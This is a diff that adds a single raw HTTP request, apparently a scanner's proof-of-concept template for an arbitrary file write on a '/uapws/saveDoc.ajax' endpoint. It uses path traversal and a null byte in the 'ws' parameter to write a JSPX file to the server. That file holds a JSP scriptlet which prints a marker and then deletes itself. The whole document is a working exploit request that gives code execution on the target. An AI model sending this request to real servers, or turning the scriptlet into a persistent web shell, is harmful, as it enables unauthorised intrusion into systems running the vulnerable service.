@@ -1,0 +1,12 @@
+POST /uapws/saveDoc.ajax?ws=/../../1.jspx%00 HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/118.0
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 283
+
+content=<hi xmlns:hi="http://java.sun.com/JSP/Page">
+      <hi:directive.page import="java.util.*,java.io.*,java.net.*"/>
+   <hi:scriptlet>
+            out.println("asdaaa!");new java.io.File(application.getRealPath(request.getServletPath())).delete(); 
+   </hi:scriptlet>
+</hi>
